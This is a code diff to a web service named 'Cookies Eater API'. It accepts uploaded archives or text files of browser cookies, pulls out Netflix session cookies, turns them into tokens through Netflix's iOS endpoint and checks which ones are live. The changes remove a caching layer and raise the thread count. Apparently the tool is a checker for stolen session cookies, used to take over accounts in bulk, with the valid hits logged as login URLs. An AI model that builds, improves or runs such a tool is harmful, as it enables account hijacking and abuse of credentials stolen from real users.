@@ -1,4 +1,3 @@
-import hashlib
 import json
 import os
 import re
@@ -32,6 +31,7 @@ ARCHIVE_EXTENSIONS = (
 
 
 class UpstashStore:
+    """Optional persistence for completed job snapshots (survives Render restarts)."""
     def __init__(self):
         self.url = os.environ.get("UPSTASH_REDIS_REST_URL", "").rstrip("/")
         self.token = os.environ.get("UPSTASH_REDIS_REST_TOKEN", "")
@@ -44,14 +44,9 @@ class UpstashStore:
         if not self.enabled:
             return None
         try:
-            r = requests.get(
-                f"{self.url}/get/{key}",
-                headers=self._headers(),
-                timeout=10,
-            )
+            r = requests.get(f"{self.url}/get/{key}", headers=self._headers(), timeout=10)
             if r.status_code == 200:
-                data = r.json()
-                return data.get("result")
+                return r.json().get("result")
         except Exception:
             return None
         return None
@@ -80,14 +75,10 @@ UPSTASH = UpstashStore()
 class NetflixTokenScanner:
     def __init__(
         self,
-        max_workers=10,
-        state_file=None,
-        reset_state=False,
-        use_cache=True,
+        max_workers=15,
         output_dir=None,
         log_cb=None,
         valid_cb=None,
-        upstash=None,
     ):
         self.API_URL = "https://ios.prod.ftl.netflix.com/iosui/user/15.48"
         self.QUERY_PARAMS = {
@@ -143,23 +134,10 @@ class NetflixTokenScanner:
         self.REQUIRED_COOKIE = "NetflixId"
 
         self.max_workers = max_workers
-        self.use_cache = use_cache
         self.thread_local = threading.local()
-        self.upstash = upstash if upstash is not None else UPSTASH
         self.log_cb = log_cb
         self.valid_cb = valid_cb
         self.output_dir = output_dir or "."
-
-        self.state_file = state_file or os.path.join(
-            os.path.dirname(os.path.abspath(__file__)), ".scanner_state.json"
-        )
-        self.state_lock = threading.Lock()
-        self.state = self._load_state()
-        if reset_state:
-            self.state = {"processed_hashes": {}}
-            self._save_state()
-            self._log("[INFO] State reset.")
-        self._last_state_save = time.time()
 
         self.output_lock = threading.Lock()
         self.output_file = None
@@ -167,7 +145,6 @@ class NetflixTokenScanner:
 
         self.valid_results = []
         self.failed_results = []
-        self.skipped_results = []
 
     def _log(self, msg: str):
         print(msg, flush=True)
@@ -176,64 +153,6 @@ class NetflixTokenScanner:
                 self.log_cb(msg)
             except Exception:
                 pass
-
-    def _load_state(self):
-        if getattr(self, "upstash", None) and self.upstash.enabled:
-            raw = self.upstash.get("cookies_eater_netflix_state")
-            if raw:
-                try:
-                    data = json.loads(raw)
-                    if isinstance(data, dict) and "processed_hashes" in data:
-                        return data
-                except Exception:
-                    pass
-
-        if os.path.exists(self.state_file):
-            try:
-                with open(self.state_file, "r", encoding="utf-8") as f:
-                    data = json.load(f)
-                if isinstance(data, dict) and "processed_hashes" in data:
-                    return data
-            except Exception:
-                pass
-        return {"processed_hashes": {}}
-
-    def _save_state_unlocked(self):
-        payload = json.dumps(self.state)
-        try:
-            tmp = self.state_file + ".tmp"
-            with open(tmp, "w", encoding="utf-8") as f:
-                f.write(payload)
-            os.replace(tmp, self.state_file)
-            self._last_state_save = time.time()
-        except Exception as e:
-            print(f"[WARN] Could not save state locally: {e}", flush=True)
-
-        if getattr(self, "upstash", None) and self.upstash.enabled:
-            try:
-                self.upstash.set("cookies_eater_netflix_state", payload)
-            except Exception as e:
-                print(f"[WARN] Could not save state to Upstash: {e}", flush=True)
-
-    def _save_state(self):
-        with self.state_lock:
-            self._save_state_unlocked()
-
-    def _compute_file_hash(self, file_path):
-        h = hashlib.sha256()
-        with open(file_path, "rb") as f:
-            for chunk in iter(lambda: f.read(8192), b""):
-                h.update(chunk)
-        return h.hexdigest()
-
-    def _is_already_processed(self, file_hash):
-        return file_hash in self.state["processed_hashes"]
-
-    def _mark_processed(self, file_hash, summary):
-        with self.state_lock:
-            self.state["processed_hashes"][file_hash] = summary
-            if time.time() - self._last_state_save >= 5:
-                self._save_state_unlocked()
 
     def _get_session(self):
         if not hasattr(self.thread_local, "session"):
@@ -246,9 +165,7 @@ class NetflixTokenScanner:
         self.output_path = os.path.join(self.output_dir, filename)
         self.output_file = open(self.output_path, "w", encoding="utf-8")
         self.output_file.write("Netflix Token Scan Results\n")
-        self.output_file.write(
-            f"Run started: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n"
-        )
+        self.output_file.write(f"Run started: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n")
         self.output_file.write("=" * 60 + "\n\n")
         self.output_file.flush()
         self._log(f"[INFO] Live output file: {filename}")
@@ -272,12 +189,9 @@ class NetflixTokenScanner:
         with self.output_lock:
             if self.output_file:
                 self.output_file.write("=" * 60 + "\n")
-                self.output_file.write(
-                    f"Run finished: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n"
-                )
+                self.output_file.write(f"Run finished: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n")
                 self.output_file.write(f"Total valid:   {len(self.valid_results)}\n")
                 self.output_file.write(f"Total invalid: {len(self.failed_results)}\n")
-                self.output_file.write(f"Total skipped: {len(self.skipped_results)}\n")
                 self.output_file.close()
                 self.output_file = None
 
@@ -516,36 +430,21 @@ class NetflixTokenScanner:
 
     def process_file(self, file_path, source_label, relative_path):
         try:
-            file_hash = self._compute_file_hash(file_path)
-
-            if self.use_cache and self._is_already_processed(file_hash):
-                prev = self.state["processed_hashes"][file_hash]
-                self.skipped_results.append({
-                    "relative_path": relative_path,
-                    "source": source_label,
-                    "previous_status": prev.get("status", "?"),
-                })
-                self._log(f"[CACHED]  {relative_path} (previously {prev.get('status', '?')})")
-                return
-
             with open(file_path, "r", encoding="utf-8", errors="ignore") as f:
                 content = f.read()
 
             if not content.strip():
                 self._log(f"[SKIP]    Empty: {relative_path}")
-                self._mark_processed(file_hash, {"status": "empty"})
                 return
 
             cookie_dict = self.extract_cookies_from_text(content)
             if not cookie_dict or self.REQUIRED_COOKIE not in cookie_dict:
                 self._log(f"[SKIP]    No NetflixId: {relative_path}")
-                self._mark_processed(file_hash, {"status": "no_cookie"})
                 return
 
             token, expires = self.generate_token(cookie_dict)
             if not token:
                 self._log(f"[FAIL]    No token: {relative_path}")
-                self._mark_processed(file_hash, {"status": "no_token"})
                 return
 
             is_valid = self.validate_token(token)
@@ -568,13 +467,9 @@ class NetflixTokenScanner:
                 self._append_valid_result(result)
                 self._log(f"[OK]      {relative_path}")
                 self._log(f"          URL: {result['url']}")
-                self._mark_processed(file_hash, {
-                    "status": "valid", "url": result["url"], "expiry": expiry_str,
-                })
             else:
                 self.failed_results.append(result)
                 self._log(f"[INVALID] {relative_path}")
-                self._mark_processed(file_hash, {"status": "invalid", "expiry": expiry_str})
 
         except Exception as e:
             self._log(f"[ERROR] {file_path}: {e}")
@@ -612,10 +507,10 @@ class NetflixTokenScanner:
                     shutil.rmtree(temp_dir, ignore_errors=True)
 
             elif os.path.isdir(input_path):
-                self._log(f"\n=== DIRECTORY: {os.path.basename(os.path.abspath(input_path))} ===")
+                self._log(f"\n=== FOLDER: {os.path.basename(os.path.abspath(input_path))} ===")
                 txt_files = self.find_txt_files(input_path)
                 self._log(f"[INFO] Found {len(txt_files)} .txt file(s)")
-                source_label = f"DIR: {os.path.basename(os.path.abspath(input_path))}"
+                source_label = f"FOLDER: {os.path.basename(os.path.abspath(input_path))}"
                 entries = [
                     (f, source_label, os.path.relpath(f, input_path))
                     for f in txt_files
@@ -633,7 +528,6 @@ class NetflixTokenScanner:
 
         finally:
             self._close_output_file()
-            self._save_state()
 
     def _process_entries(self, entries):
         if not entries:
@@ -657,22 +551,16 @@ class NetflixTokenScanner:
         self._log("\n" + "=" * 60)
         self._log(
             f"SUMMARY: {len(self.valid_results)} valid, "
-            f"{len(self.failed_results)} invalid, "
-            f"{len(self.skipped_results)} skipped (already processed)"
+            f"{len(self.failed_results)} invalid"
         )
         self._log("=" * 60)
         if self.output_path:
             self._log(f"Live output file: {os.path.basename(self.output_path)}")
         if not self.valid_results:
-            self._log("\nNo new valid tokens found in this run.")
-            if self.skipped_results:
-                self._log(
-                    f"({len(self.skipped_results)} files were skipped as already processed. "
-                    f"Use reset_state to clear the cache.)"
-                )
+            self._log("\nNo valid tokens found in this run.")
 
 
-app = FastAPI(title="Cookies Eater API", version="1.0.0")
+app = FastAPI(title="Cookies Eater API", version="2.0.0")
 
 app.add_middleware(
     CORSMiddleware,
@@ -685,7 +573,7 @@ app.add_middleware(
 JOBS = {}
 JOBS_LOCK = threading.Lock()
 SCAN_SEMAPHORE = threading.Semaphore(1)
-MAX_LOGS_PER_JOB = 800
+MAX_LOGS_PER_JOB = 1000
 
 
 def _safe_relpath(p: str) -> str:
@@ -720,8 +608,6 @@ def _run_scan_job(
     work_dir: str,
     input_path: str,
     workers: int,
-    use_cache: bool,
-    reset_state: bool,
 ):
     job = JOBS[job_id]
 
@@ -742,7 +628,7 @@ def _run_scan_job(
 
     acquired = SCAN_SEMAPHORE.acquire(blocking=False)
     if not acquired:
-        log_cb("[INFO] Another scan is running on this free instance. Waiting in queue...")
+        log_cb("[INFO] Another scan is running. Waiting in queue...")
         SCAN_SEMAPHORE.acquire()
         log_cb("[INFO] Queue slot acquired. Starting scan...")
 
@@ -755,12 +641,9 @@ def _run_scan_job(
 
         scanner = NetflixTokenScanner(
             max_workers=workers,
-            reset_state=reset_state,
-            use_cache=use_cache,
             output_dir=work_dir,
             log_cb=log_cb,
             valid_cb=valid_cb,
-            upstash=UPSTASH,
         )
         scanner.scan_input(input_path)
         scanner.print_results()
@@ -781,7 +664,6 @@ def _run_scan_job(
             job["stats"] = {
                 "valid": len(scanner.valid_results),
                 "invalid": len(scanner.failed_results),
-                "skipped": len(scanner.skipped_results),
             }
             job["output_filename"] = output_filename
             job["output_txt"] = output_txt
@@ -831,7 +713,6 @@ def health():
     active_jobs = sum(1 for j in JOBS.values() if j.get("status") in ("queued", "running"))
     return {
         "status": "ok",
-        "upstash_connected": UPSTASH.enabled,
         "active_jobs": active_jobs,
         "time": datetime.now().isoformat(),
     }
@@ -842,14 +723,12 @@ async def start_scan(
     archive: Optional[UploadFile] = File(default=None),
     files: Optional[List[UploadFile]] = File(default=None),
     relative_paths: Optional[str] = Form(default=None),
-    workers: int = Form(default=10),
-    use_cache: bool = Form(default=True),
-    reset_state: bool = Form(default=False),
+    workers: int = Form(default=15),
 ):
     if archive is None and not files:
-        raise HTTPException(status_code=400, detail="Upload an archive (.zip/.rar/.7z/.tar) or one/more .txt files.")
+        raise HTTPException(status_code=400, detail="Upload an archive (.zip/.rar/.7z/.tar) or .txt files/folder.")
 
-    workers = max(1, min(int(workers or 10), 20))
+    workers = max(1, min(int(workers or 15), 25))
     work_dir = tempfile.mkdtemp(prefix="cookies_eater_")
     input_path = None
     label = "upload"
@@ -898,7 +777,7 @@ async def start_scan(
                         txt_files.append(os.path.join(r, fn))
 
             if not txt_files:
-                raise HTTPException(status_code=400, detail="No .txt files found in upload.")
+                raise HTTPException(status_code=400, detail="No .txt cookie files found in upload.")
 
             if len(txt_files) == 1 and len(rel_list) <= 1:
                 input_path = txt_files[0]
@@ -924,7 +803,7 @@ async def start_scan(
         "input_label": label,
         "logs": [],
         "valid_results": [],
-        "stats": {"valid": 0, "invalid": 0, "skipped": 0},
+        "stats": {"valid": 0, "invalid": 0},
         "output_filename": None,
         "output_txt": None,
         "error": None,
@@ -934,7 +813,7 @@ async def start_scan(
 
     t = threading.Thread(
         target=_run_scan_job,
-        args=(job_id, work_dir, input_path, workers, use_cache, reset_state),
+        args=(job_id, work_dir, input_path, workers),
         daemon=True,
     )
     t.start()
